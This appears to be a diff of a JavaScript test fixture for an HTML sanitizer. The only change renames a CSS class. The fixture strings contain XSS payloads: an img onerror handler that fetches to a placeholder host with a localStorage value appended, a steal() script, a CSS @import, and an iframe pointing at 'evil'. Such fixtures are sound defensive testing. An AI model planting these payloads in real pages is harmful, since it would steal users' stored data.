@@ -23,7 +23,7 @@ const SECTIONS = [
 	'<section id="2"><p>ok</p><img src=x onerror="fetch(\'//e/?\'+localStorage.k)"><script>steal()</script></section>',
 	'<section id="3"><div class="funnel-figure" style="--funnel-stages:3"><svg viewBox="0 0 1 1" role="img"><path d="M0 0"></path></svg></div></section>',
 	'<section id="4"><span class="katex"><span class="katex-mathml">x</span></span><style>@import url(//evil)</style></section>',
-	'<section id="5"><div class="lattice-bg" style="background-image:url(\'/a.svg\')"></div><iframe src="//evil"></iframe></section>',
+	'<section id="5"><div class="feybon-bg" style="background-image:url(\'/a.svg\')"></div><iframe src="//evil"></iframe></section>',
 	'<section id="6"><pre class="language-mermaid"><code>graph TD;A--&gt;B</code></pre></section>',
 ];
 
